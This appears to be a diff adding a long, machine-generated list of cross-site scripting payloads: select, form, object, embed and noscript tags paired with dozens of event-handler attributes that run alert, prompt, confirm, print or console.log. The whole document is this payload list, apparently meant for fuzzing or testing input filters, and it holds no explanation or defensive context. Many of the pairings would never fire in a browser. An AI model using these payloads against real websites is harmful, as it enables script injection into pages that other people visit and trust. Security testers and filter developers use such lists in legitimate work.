+<select onfocusin="print()" />
+<select src=x onfocusin=print()>
+<select onfocusout=alert(String.fromCharCode(88,83,83))>
+<select onfocusout="alert(String.fromCharCode(88,83,83))" />
+<select src=x onfocusout=alert(String.fromCharCode(88,83,83))>
+<select onhashchange=console.log(1)>
+<select onhashchange="console.log(1)" />
+<select src=x onhashchange=console.log(1)>
+<select onmessage=alert(/xss/)>
+<select onmessage="alert(/xss/)" />
+<select src=x onmessage=alert(/xss/)>
+<select onpageshow=alert(1)>
+<select onpageshow="alert(1)" />
+<select src=x onpageshow=alert(1)>
+<select onpopstate=alert(document.domain)>
+<select onpopstate="alert(document.domain)" />
+<select src=x onpopstate=alert(document.domain)>
+<select onreset=prompt(1)>
+<select onreset="prompt(1)" />
+<select src=x onreset=prompt(1)>
+<select onsearch=confirm(1)>
+<select onsearch="confirm(1)" />
+<select src=x onsearch=confirm(1)>
+<select onshow=print()>
+<select onshow="print()" />
+<select src=x onshow=print()>
+<select onstalled=alert(String.fromCharCode(88,83,83))>
+<select onstalled="alert(String.fromCharCode(88,83,83))" />
+<select src=x onstalled=alert(String.fromCharCode(88,83,83))>
+<form onload=print()>
+<form onload="print()" />
+<form src=x onload=print()>
+<form onerror=alert(String.fromCharCode(88,83,83))>
+<form onerror="alert(String.fromCharCode(88,83,83))" />
+<form src=x onerror=alert(String.fromCharCode(88,83,83))>
+<form onmouseover=console.log(1)>
+<form onmouseover="console.log(1)" />
+<form src=x onmouseover=console.log(1)>
+<form onclick=alert(/xss/)>
+<form onclick="alert(/xss/)" />
+<form src=x onclick=alert(/xss/)>
+<form onfocus=alert(1)>
+<form onfocus="alert(1)" />
+<form src=x onfocus=alert(1)>
+<form onanimationstart=alert(document.domain)>
+<form onanimationstart="alert(document.domain)" />
+<form src=x onanimationstart=alert(document.domain)>
+<form ontoggle=prompt(1)>
+<form ontoggle="prompt(1)" />
+<form src=x ontoggle=prompt(1)>
+<form onpointerenter=confirm(1)>
+<form onpointerenter="confirm(1)" />
+<form src=x onpointerenter=confirm(1)>
+<form onmouseenter=print()>
+<form onmouseenter="print()" />
+<form src=x onmouseenter=print()>
+<form onmouseleave=alert(String.fromCharCode(88,83,83))>
+<form onmouseleave="alert(String.fromCharCode(88,83,83))" />
+<form src=x onmouseleave=alert(String.fromCharCode(88,83,83))>
+<form onkeydown=console.log(1)>
+<form onkeydown="console.log(1)" />
+<form src=x onkeydown=console.log(1)>
+<form onkeyup=alert(/xss/)>
+<form onkeyup="alert(/xss/)" />
+<form src=x onkeyup=alert(/xss/)>
+<form onkeypress=alert(1)>
+<form onkeypress="alert(1)" />
+<form src=x onkeypress=alert(1)>
+<form onchange=alert(document.domain)>
+<form onchange="alert(document.domain)" />
+<form src=x onchange=alert(document.domain)>
+<form onsubmit=prompt(1)>
+<form onsubmit="prompt(1)" />
+<form src=x onsubmit=prompt(1)>
+<form oninput=confirm(1)>
+<form oninput="confirm(1)" />
+<form src=x oninput=confirm(1)>
+<form onwheel=print()>
+<form onwheel="print()" />
+<form src=x onwheel=print()>
+<form onscroll=alert(String.fromCharCode(88,83,83))>
+<form onscroll="alert(String.fromCharCode(88,83,83))" />
+<form src=x onscroll=alert(String.fromCharCode(88,83,83))>
+<form ontransitionend=console.log(1)>
+<form ontransitionend="console.log(1)" />
+<form src=x ontransitionend=console.log(1)>
+<form onanimationend=alert(/xss/)>
+<form onanimationend="alert(/xss/)" />
+<form src=x onanimationend=alert(/xss/)>
+<form onbeforeunload=alert(1)>
+<form onbeforeunload="alert(1)" />
+<form src=x onbeforeunload=alert(1)>
+<form oncontextmenu=alert(document.domain)>
+<form oncontextmenu="alert(document.domain)" />
+<form src=x oncontextmenu=alert(document.domain)>
+<form ondblclick=prompt(1)>
+<form ondblclick="prompt(1)" />
+<form src=x ondblclick=prompt(1)>
+<form onmousedown=confirm(1)>
+<form onmousedown="confirm(1)" />
+<form src=x onmousedown=confirm(1)>
+<form onmouseup=print()>
+<form onmouseup="print()" />
+<form src=x onmouseup=print()>
+<form onplay=alert(String.fromCharCode(88,83,83))>
+<form onplay="alert(String.fromCharCode(88,83,83))" />
+<form src=x onplay=alert(String.fromCharCode(88,83,83))>
+<form onloadeddata=console.log(1)>
+<form onloadeddata="console.log(1)" />
+<form src=x onloadeddata=console.log(1)>
+<form oncanplay=alert(/xss/)>
+<form oncanplay="alert(/xss/)" />
+<form src=x oncanplay=alert(/xss/)>
+<form onprogress=alert(1)>
+<form onprogress="alert(1)" />
+<form src=x onprogress=alert(1)>
+<form onbegin=alert(document.domain)>
+<form onbegin="alert(document.domain)" />
+<form src=x onbegin=alert(document.domain)>
+<form onend=prompt(1)>
+<form onend="prompt(1)" />
+<form src=x onend=prompt(1)>
+<form onfilter=confirm(1)>
+<form onfilter="confirm(1)" />
+<form src=x onfilter=confirm(1)>
+<form onactivate=print()>
+<form onactivate="print()" />
+<form src=x onactivate=print()>
+<form onfocusin=alert(String.fromCharCode(88,83,83))>
+<form onfocusin="alert(String.fromCharCode(88,83,83))" />
+<form src=x onfocusin=alert(String.fromCharCode(88,83,83))>
+<form onfocusout=console.log(1)>
+<form onfocusout="console.log(1)" />
+<form src=x onfocusout=console.log(1)>
+<form onhashchange=alert(/xss/)>
+<form onhashchange="alert(/xss/)" />
+<form src=x onhashchange=alert(/xss/)>
+<form onmessage=alert(1)>
+<form onmessage="alert(1)" />
+<form src=x onmessage=alert(1)>
+<form onpageshow=alert(document.domain)>
+<form onpageshow="alert(document.domain)" />
+<form src=x onpageshow=alert(document.domain)>
+<form onpopstate=prompt(1)>
+<form onpopstate="prompt(1)" />
+<form src=x onpopstate=prompt(1)>
+<form onreset=confirm(1)>
+<form onreset="confirm(1)" />
+<form src=x onreset=confirm(1)>
+<form onsearch=print()>
+<form onsearch="print()" />
+<form src=x onsearch=print()>
+<form onshow=alert(String.fromCharCode(88,83,83))>
+<form onshow="alert(String.fromCharCode(88,83,83))" />
+<form src=x onshow=alert(String.fromCharCode(88,83,83))>
+<form onstalled=console.log(1)>
+<form onstalled="console.log(1)" />
+<form src=x onstalled=console.log(1)>
+<object onload=alert(String.fromCharCode(88,83,83))>
+<object onload="alert(String.fromCharCode(88,83,83))" />
+<object src=x onload=alert(String.fromCharCode(88,83,83))>
+<object onerror=console.log(1)>
+<object onerror="console.log(1)" />
+<object src=x onerror=console.log(1)>
+<object onmouseover=alert(/xss/)>
+<object onmouseover="alert(/xss/)" />
+<object src=x onmouseover=alert(/xss/)>
+<object onclick=alert(1)>
+<object onclick="alert(1)" />
+<object src=x onclick=alert(1)>
+<object onfocus=alert(document.domain)>
+<object onfocus="alert(document.domain)" />
+<object src=x onfocus=alert(document.domain)>
+<object onanimationstart=prompt(1)>
+<object onanimationstart="prompt(1)" />
+<object src=x onanimationstart=prompt(1)>
+<object ontoggle=confirm(1)>
+<object ontoggle="confirm(1)" />
+<object src=x ontoggle=confirm(1)>
+<object onpointerenter=print()>
+<object onpointerenter="print()" />
+<object src=x onpointerenter=print()>
+<object onmouseenter=alert(String.fromCharCode(88,83,83))>
+<object onmouseenter="alert(String.fromCharCode(88,83,83))" />
+<object src=x onmouseenter=alert(String.fromCharCode(88,83,83))>
+<object onmouseleave=console.log(1)>
+<object onmouseleave="console.log(1)" />
+<object src=x onmouseleave=console.log(1)>
+<object onkeydown=alert(/xss/)>
+<object onkeydown="alert(/xss/)" />
+<object src=x onkeydown=alert(/xss/)>
+<object onkeyup=alert(1)>
+<object onkeyup="alert(1)" />
+<object src=x onkeyup=alert(1)>
+<object onkeypress=alert(document.domain)>
+<object onkeypress="alert(document.domain)" />
+<object src=x onkeypress=alert(document.domain)>
+<object onchange=prompt(1)>
+<object onchange="prompt(1)" />
+<object src=x onchange=prompt(1)>
+<object onsubmit=confirm(1)>
+<object onsubmit="confirm(1)" />
+<object src=x onsubmit=confirm(1)>
+<object oninput=print()>
+<object oninput="print()" />
+<object src=x oninput=print()>
+<object onwheel=alert(String.fromCharCode(88,83,83))>
+<object onwheel="alert(String.fromCharCode(88,83,83))" />
+<object src=x onwheel=alert(String.fromCharCode(88,83,83))>
+<object onscroll=console.log(1)>
+<object onscroll="console.log(1)" />
+<object src=x onscroll=console.log(1)>
+<object ontransitionend=alert(/xss/)>
+<object ontransitionend="alert(/xss/)" />
+<object src=x ontransitionend=alert(/xss/)>
+<object onanimationend=alert(1)>
+<object onanimationend="alert(1)" />
+<object src=x onanimationend=alert(1)>
+<object onbeforeunload=alert(document.domain)>
+<object onbeforeunload="alert(document.domain)" />
+<object src=x onbeforeunload=alert(document.domain)>
+<object oncontextmenu=prompt(1)>
+<object oncontextmenu="prompt(1)" />
+<object src=x oncontextmenu=prompt(1)>
+<object ondblclick=confirm(1)>
+<object ondblclick="confirm(1)" />
+<object src=x ondblclick=confirm(1)>
+<object onmousedown=print()>
+<object onmousedown="print()" />
+<object src=x onmousedown=print()>
+<object onmouseup=alert(String.fromCharCode(88,83,83))>
+<object onmouseup="alert(String.fromCharCode(88,83,83))" />
+<object src=x onmouseup=alert(String.fromCharCode(88,83,83))>
+<object onplay=console.log(1)>
+<object onplay="console.log(1)" />
+<object src=x onplay=console.log(1)>
+<object onloadeddata=alert(/xss/)>
+<object onloadeddata="alert(/xss/)" />
+<object src=x onloadeddata=alert(/xss/)>
+<object oncanplay=alert(1)>
+<object oncanplay="alert(1)" />
+<object src=x oncanplay=alert(1)>
+<object onprogress=alert(document.domain)>
+<object onprogress="alert(document.domain)" />
+<object src=x onprogress=alert(document.domain)>
+<object onbegin=prompt(1)>
+<object onbegin="prompt(1)" />
+<object src=x onbegin=prompt(1)>
+<object onend=confirm(1)>
+<object onend="confirm(1)" />
+<object src=x onend=confirm(1)>
+<object onfilter=print()>
+<object onfilter="print()" />
+<object src=x onfilter=print()>
+<object onactivate=alert(String.fromCharCode(88,83,83))>
+<object onactivate="alert(String.fromCharCode(88,83,83))" />
+<object src=x onactivate=alert(String.fromCharCode(88,83,83))>
+<object onfocusin=console.log(1)>
+<object onfocusin="console.log(1)" />
+<object src=x onfocusin=console.log(1)>
+<object onfocusout=alert(/xss/)>
+<object onfocusout="alert(/xss/)" />
+<object src=x onfocusout=alert(/xss/)>
+<object onhashchange=alert(1)>
+<object onhashchange="alert(1)" />
+<object src=x onhashchange=alert(1)>
+<object onmessage=alert(document.domain)>
+<object onmessage="alert(document.domain)" />
+<object src=x onmessage=alert(document.domain)>
+<object onpageshow=prompt(1)>
+<object onpageshow="prompt(1)" />
+<object src=x onpageshow=prompt(1)>
+<object onpopstate=confirm(1)>
+<object onpopstate="confirm(1)" />
+<object src=x onpopstate=confirm(1)>
+<object onreset=print()>
+<object onreset="print()" />
+<object src=x onreset=print()>
+<object onsearch=alert(String.fromCharCode(88,83,83))>
+<object onsearch="alert(String.fromCharCode(88,83,83))" />
+<object src=x onsearch=alert(String.fromCharCode(88,83,83))>
+<object onshow=console.log(1)>
+<object onshow="console.log(1)" />
+<object src=x onshow=console.log(1)>
+<object onstalled=alert(/xss/)>
+<object onstalled="alert(/xss/)" />
+<object src=x onstalled=alert(/xss/)>
+<embed onload=console.log(1)>
+<embed onload="console.log(1)" />
+<embed src=x onload=console.log(1)>
+<embed onerror=alert(/xss/)>
+<embed onerror="alert(/xss/)" />
+<embed src=x onerror=alert(/xss/)>
+<embed onmouseover=alert(1)>
+<embed onmouseover="alert(1)" />
+<embed src=x onmouseover=alert(1)>
+<embed onclick=alert(document.domain)>
+<embed onclick="alert(document.domain)" />
+<embed src=x onclick=alert(document.domain)>
+<embed onfocus=prompt(1)>
+<embed onfocus="prompt(1)" />
+<embed src=x onfocus=prompt(1)>
+<embed onanimationstart=confirm(1)>
+<embed onanimationstart="confirm(1)" />
+<embed src=x onanimationstart=confirm(1)>
+<embed ontoggle=print()>
+<embed ontoggle="print()" />
+<embed src=x ontoggle=print()>
+<embed onpointerenter=alert(String.fromCharCode(88,83,83))>
+<embed onpointerenter="alert(String.fromCharCode(88,83,83))" />
+<embed src=x onpointerenter=alert(String.fromCharCode(88,83,83))>
+<embed onmouseenter=console.log(1)>
+<embed onmouseenter="console.log(1)" />
+<embed src=x onmouseenter=console.log(1)>
+<embed onmouseleave=alert(/xss/)>
+<embed onmouseleave="alert(/xss/)" />
+<embed src=x onmouseleave=alert(/xss/)>
+<embed onkeydown=alert(1)>
+<embed onkeydown="alert(1)" />
+<embed src=x onkeydown=alert(1)>
+<embed onkeyup=alert(document.domain)>
+<embed onkeyup="alert(document.domain)" />
+<embed src=x onkeyup=alert(document.domain)>
+<embed onkeypress=prompt(1)>
+<embed onkeypress="prompt(1)" />
+<embed src=x onkeypress=prompt(1)>
+<embed onchange=confirm(1)>
+<embed onchange="confirm(1)" />
+<embed src=x onchange=confirm(1)>
+<embed onsubmit=print()>
+<embed onsubmit="print()" />
+<embed src=x onsubmit=print()>
+<embed oninput=alert(String.fromCharCode(88,83,83))>
+<embed oninput="alert(String.fromCharCode(88,83,83))" />
+<embed src=x oninput=alert(String.fromCharCode(88,83,83))>
+<embed onwheel=console.log(1)>
+<embed onwheel="console.log(1)" />
+<embed src=x onwheel=console.log(1)>
+<embed onscroll=alert(/xss/)>
+<embed onscroll="alert(/xss/)" />
+<embed src=x onscroll=alert(/xss/)>
+<embed ontransitionend=alert(1)>
+<embed ontransitionend="alert(1)" />
+<embed src=x ontransitionend=alert(1)>
+<embed onanimationend=alert(document.domain)>
+<embed onanimationend="alert(document.domain)" />
+<embed src=x onanimationend=alert(document.domain)>
+<embed onbeforeunload=prompt(1)>
+<embed onbeforeunload="prompt(1)" />
+<embed src=x onbeforeunload=prompt(1)>
+<embed oncontextmenu=confirm(1)>
+<embed oncontextmenu="confirm(1)" />
+<embed src=x oncontextmenu=confirm(1)>
+<embed ondblclick=print()>
+<embed ondblclick="print()" />
+<embed src=x ondblclick=print()>
+<embed onmousedown=alert(String.fromCharCode(88,83,83))>
+<embed onmousedown="alert(String.fromCharCode(88,83,83))" />
+<embed src=x onmousedown=alert(String.fromCharCode(88,83,83))>
+<embed onmouseup=console.log(1)>
+<embed onmouseup="console.log(1)" />
+<embed src=x onmouseup=console.log(1)>
+<embed onplay=alert(/xss/)>
+<embed onplay="alert(/xss/)" />
+<embed src=x onplay=alert(/xss/)>
+<embed onloadeddata=alert(1)>
+<embed onloadeddata="alert(1)" />
+<embed src=x onloadeddata=alert(1)>
+<embed oncanplay=alert(document.domain)>
+<embed oncanplay="alert(document.domain)" />
+<embed src=x oncanplay=alert(document.domain)>
+<embed onprogress=prompt(1)>
+<embed onprogress="prompt(1)" />
+<embed src=x onprogress=prompt(1)>
+<embed onbegin=confirm(1)>
+<embed onbegin="confirm(1)" />
+<embed src=x onbegin=confirm(1)>
+<embed onend=print()>
+<embed onend="print()" />
+<embed src=x onend=print()>
+<embed onfilter=alert(String.fromCharCode(88,83,83))>
+<embed onfilter="alert(String.fromCharCode(88,83,83))" />
+<embed src=x onfilter=alert(String.fromCharCode(88,83,83))>
+<embed onactivate=console.log(1)>
+<embed onactivate="console.log(1)" />
+<embed src=x onactivate=console.log(1)>
+<embed onfocusin=alert(/xss/)>
+<embed onfocusin="alert(/xss/)" />
+<embed src=x onfocusin=alert(/xss/)>
+<embed onfocusout=alert(1)>
+<embed onfocusout="alert(1)" />
+<embed src=x onfocusout=alert(1)>
+<embed onhashchange=alert(document.domain)>
+<embed onhashchange="alert(document.domain)" />
+<embed src=x onhashchange=alert(document.domain)>
+<embed onmessage=prompt(1)>
+<embed onmessage="prompt(1)" />
+<embed src=x onmessage=prompt(1)>
+<embed onpageshow=confirm(1)>
+<embed onpageshow="confirm(1)" />
+<embed src=x onpageshow=confirm(1)>
+<embed onpopstate=print()>
+<embed onpopstate="print()" />
+<embed src=x onpopstate=print()>
+<embed onreset=alert(String.fromCharCode(88,83,83))>
+<embed onreset="alert(String.fromCharCode(88,83,83))" />
+<embed src=x onreset=alert(String.fromCharCode(88,83,83))>
+<embed onsearch=console.log(1)>
+<embed onsearch="console.log(1)" />
+<embed src=x onsearch=console.log(1)>
+<embed onshow=alert(/xss/)>
+<embed onshow="alert(/xss/)" />
+<embed src=x onshow=alert(/xss/)>
+<embed onstalled=alert(1)>
+<embed onstalled="alert(1)" />
+<embed src=x onstalled=alert(1)>
+<noscript onload=alert(/xss/)>
+<noscript onload="alert(/xss/)" />
+<noscript src=x onload=alert(/xss/)>
+<noscript onerror=alert(1)>
+<noscript onerror="alert(1)" />
+<noscript src=x onerror=alert(1)>
+<noscript onmouseover=alert(document.domain)>
+<noscript onmouseover="alert(document.domain)" />
+<noscript src=x onmouseover=alert(document.domain)>
+<noscript onclick=prompt(1)>
+<noscript onclick="prompt(1)" />
+<noscript src=x onclick=prompt(1)>
+<noscript onfocus=confirm(1)>
+<noscript onfocus="confirm(1)" />
+<noscript src=x onfocus=confirm(1)>
+<noscript onanimationstart=print()>
+<noscript onanimationstart="print()" />
+<noscript src=x onanimationstart=print()>
+<noscript ontoggle=alert(String.fromCharCode(88,83,83))>
+<noscript ontoggle="alert(String.fromCharCode(88,83,83))" />
+<noscript src=x ontoggle=alert(String.fromCharCode(88,83,83))>
+<noscript onpointerenter=console.log(1)>
+<noscript onpointerenter="console.log(1)" />
+<noscript src=x onpointerenter=console.log(1)>
+<noscript onmouseenter=alert(/xss/)>
+<noscript onmouseenter="alert(/xss/)" />
+<noscript src=x onmouseenter=alert(/xss/)>
+<noscript onmouseleave=alert(1)>
+<noscript onmouseleave="alert(1)" />
+<noscript src=x onmouseleave=alert(1)>
+<noscript onkeydown=alert(document.domain)>
+<noscript onkeydown="alert(document.domain)" />
+<noscript src=x onkeydown=alert(document.domain)>
+<noscript onkeyup=prompt(1)>
+<noscript onkeyup="prompt(1)" />
+<noscript src=x onkeyup=prompt(1)>
+<noscript onkeypress=confirm(1)>
+<noscript onkeypress="confirm(1)" />
+<noscript src=x onkeypress=confirm(1)>
+<noscript onchange=print()>
+<noscript onchange="print()" />
+<noscript src=x onchange=print()>
+<noscript onsubmit=alert(String.fromCharCode(88,83,83))>
+<noscript onsubmit="alert(String.fromCharCode(88,83,83))" />
+<noscript src=x onsubmit=alert(String.fromCharCode(88,83,83))>
+<noscript oninput=console.log(1)>
+<noscript oninput="console.log(1)" />
+<noscript src=x oninput=console.log(1)>
+<noscript onwheel=alert(/xss/)>
+<noscript onwheel="alert(/xss/)" />
+<noscript src=x onwheel=alert(/xss/)>
+<noscript onscroll=alert(1)>
+<noscript onscroll="alert(1)" />
+<noscript src=x onscroll=alert(1)>
+<noscript ontransitionend=alert(document.domain)>
+<noscript ontransitionend="alert(document.domain)" />
+<noscript src=x ontransitionend=alert(document.domain)>
+<noscript onanimationend=prompt(1)>
+<noscript onanimationend="prompt(1)" />
+<noscript src=x onanimationend=prompt(1)>
+<noscript onbeforeunload=confirm(1)>
+<noscript onbeforeunload="confirm(1)" />
+<noscript src=x onbeforeunload=confirm(1)>
+<noscript oncontextmenu=print()>
+<noscript oncontextmenu="print()" />
+<noscript src=x oncontextmenu=print()>
+<noscript ondblclick=alert(String.fromCharCode(88,83,83))>
+<noscript ondblclick="alert(String.fromCharCode(88,83,83))" />
+<noscript src=x ondblclick=alert(String.fromCharCode(88,83,83))>
+<noscript onmousedown=console.log(1)>
+<noscript onmousedown="console.log(1)" />
+<noscript src=x onmousedown=console.log(1)>
+<noscript onmouseup=alert(/xss/)>
+<noscript onmouseup="alert(/xss/)" />
+<noscript src=x onmouseup=alert(/xss/)>
+<noscript onplay=alert(1)>
+<noscript onplay="alert(1)" />
+<noscript src=x onplay=alert(1)>
+<noscript onloadeddata=alert(document.domain)>
+<noscript onloadeddata="alert(document.domain)" />
+<noscript src=x onloadeddata=alert(document.domain)>
+<noscript oncanplay=prompt(1)>
+<noscript oncanplay="prompt(1)" />
+<noscript src=x oncanplay=prompt(1)>
+<noscript onprogress=confirm(1)>
+<noscript onprogress="confirm(1)" />
+<noscript src=x onprogress=confirm(1)>
+<noscript onbegin=print()>
+<noscript onbegin="print()" />
+<noscript src=x onbegin=print()>
+<noscript onend=alert(String.fromCharCode(88,83,83))>
+<noscript onend="alert(String.fromCharCode(88,83,83))" />
+<noscript src=x onend=alert(String.fromCharCode(88,83,83))>
+<noscript onfilter=console.log(1)>
+<noscript onfilter="console.log(1)" />
+<noscript src=x onfilter=console.log(1)>
+<noscript onactivate=alert(/xss/)>
+<noscript onactivate="alert(/xss/)" />
+<noscript src=x onactivate=alert(/xss/)>
+<noscript onfocusin=alert(1)>
+<noscript onfocusin="alert(1)" />
+<noscript src=x onfocusin=alert(1)>
+<noscript onfocusout=alert(document.domain)>
+<noscript onfocusout="alert(document.domain)" />
+<noscript src=x onfocusout=alert(document.domain)>
+<noscript onhashchange=prompt(1)>
+<noscript onhashchange="prompt(1)" />
+<noscript src=x onhashchange=prompt(1)>
+<noscript onmessage=confirm(1)>
+<noscript onmessage="confirm(1)" />
+<noscript src=x onmessage=confirm(1)>
+<noscript onpageshow=print()>
+<noscript onpageshow="print()" />
+<noscript src=x onpageshow=print()>
+<noscript onpopstate=alert(String.fromCharCode(88,83,83))>
+<noscript onpopstate="alert(String.fromCharCode(88,83,83))" />
+<noscript src=x onpopstate=alert(String.fromCharCode(88,83,83))>
+<noscript onreset=console.log(1)>
+<noscript onreset="console.log(1)" />
+<noscript src=x onreset=console.log(1)>
+<noscript onsearch=alert(/xss/)>
+<noscript onsearch="alert(/xss/)" />
+<noscript src=x onsearch=alert(/xss/)>
+<noscript onshow=alert(1)>
+<noscript onshow="alert(1)" />
+<noscript src=x onshow=alert(1)>
+<noscript onstalled=alert(document.domain)>
+<noscript onstalled="alert(document.domain)" />
+<noscript src=x onstalled=alert(document.domain)>
